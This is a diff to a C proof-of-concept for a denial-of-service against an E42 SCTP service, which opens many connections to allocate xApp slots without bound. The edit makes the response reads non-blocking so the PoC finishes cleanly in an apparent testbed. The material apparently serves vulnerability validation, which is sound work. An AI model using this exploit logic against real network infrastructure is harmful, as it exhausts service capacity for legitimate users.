@@ -959,19 +959,21 @@ int main(void)
         printf("[poc] Only %d connections succeeded (may indicate a limit).\\n", connected);
     }
 
-    /* Read responses to confirm allocations */
-    usleep(1000000);
+    /* @@DOS_CONNECTED above is the DoS evidence (slots allocated without a cap).
+       Do NOT do a blocking sctp_recvmsg here: a connection that got no response
+       would block forever and trip the testbed timeout (non-zero exit, no clean
+       marker). A short non-blocking drain is enough and cannot hang. */
+    usleep(200000);
     uint8_t rbuf[4096];
     struct sctp_sndrcvinfo sinfo;
-    int flags = 0;
     int responses = 0;
     for (i = 0; i < connected; i++) {
+        int flags = MSG_DONTWAIT;
         int ret = sctp_recvmsg(fds[i], rbuf, sizeof(rbuf), NULL, NULL, &sinfo, &flags);
         if (ret > 0) responses++;
     }
-    printf("[poc] Got %d/%d E42 Setup Responses (all allocated).\\n", responses, connected);
+    printf("[poc] Got %d/%d E42 Setup Responses (non-blocking).\\n", responses, connected);
 
-    /* Cleanup */
     for (i = 0; i < connected; i++) close(fds[i]);
     printf("[poc] Done. %d xApp slots allocated without bound.\\n", connected);
     return 0;
